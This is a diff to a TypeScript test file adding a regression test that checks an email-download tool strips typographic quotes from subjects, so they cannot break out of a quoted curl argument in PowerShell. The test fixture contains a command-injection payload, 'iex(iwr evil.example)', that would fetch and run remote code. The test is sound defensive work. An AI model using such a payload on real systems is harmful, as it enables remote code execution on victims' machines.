@@ -8,6 +8,12 @@ import { downloadEmail, downloadEmailInput, registerDownloadEmail } from './down
 
 const PUBLIC = 'https://mcp.example.com'
 
+// The single-quoted -o name in the suggested curl command, and the characters
+// PowerShell's tokenizer also reads as single quotes, so any of them would
+// close the quoted -o argument like an ASCII `'` (GHSA-hwg6-xmxv-fp7r).
+const CURL_NAME_RE = /-o '([^\n]*)' 'https:/u
+const POWERSHELL_QUOTES_RE = /[\u2018-\u201B]/u
+
 const EMAIL: EmailDetailRecord = {
   blobId: 'Mraw42',
   // A body the tool must never echo: only metadata belongs in the result.
@@ -114,6 +120,17 @@ describe('downloadEmail', () => {
     // The cleaned name is the one shown too, so no newline from the subject
     // reaches the metadata line.
     expect(txt.startsWith(`${name} (message/rfc822`)).toBe(true)
+  })
+
+  test('a typographic quote in the subject cannot close the quoted -o argument in PowerShell', async () => {
+    const { deps, minted } = makeDeps({
+      acct: [{ ...EMAIL, subject: 'x\u2019; iex(iwr evil.example) #\u2018\u201A\u201B' }],
+    })
+    const txt = textOf(await downloadEmail(deps, { args: { emailId: 'e1' }, token: 'tok' }))
+    const name = 'x_; iex(iwr evil.example) #___.eml'
+    expect(minted[0]?.name).toBe(name)
+    expect(txt).toContain(`curl -sS -o '${name}'`)
+    expect(CURL_NAME_RE.exec(txt)?.[1]).not.toMatch(POWERSHELL_QUOTES_RE)
   })
 
   test('format characters and leading spaces cannot disguise or hide the file name', async () => {
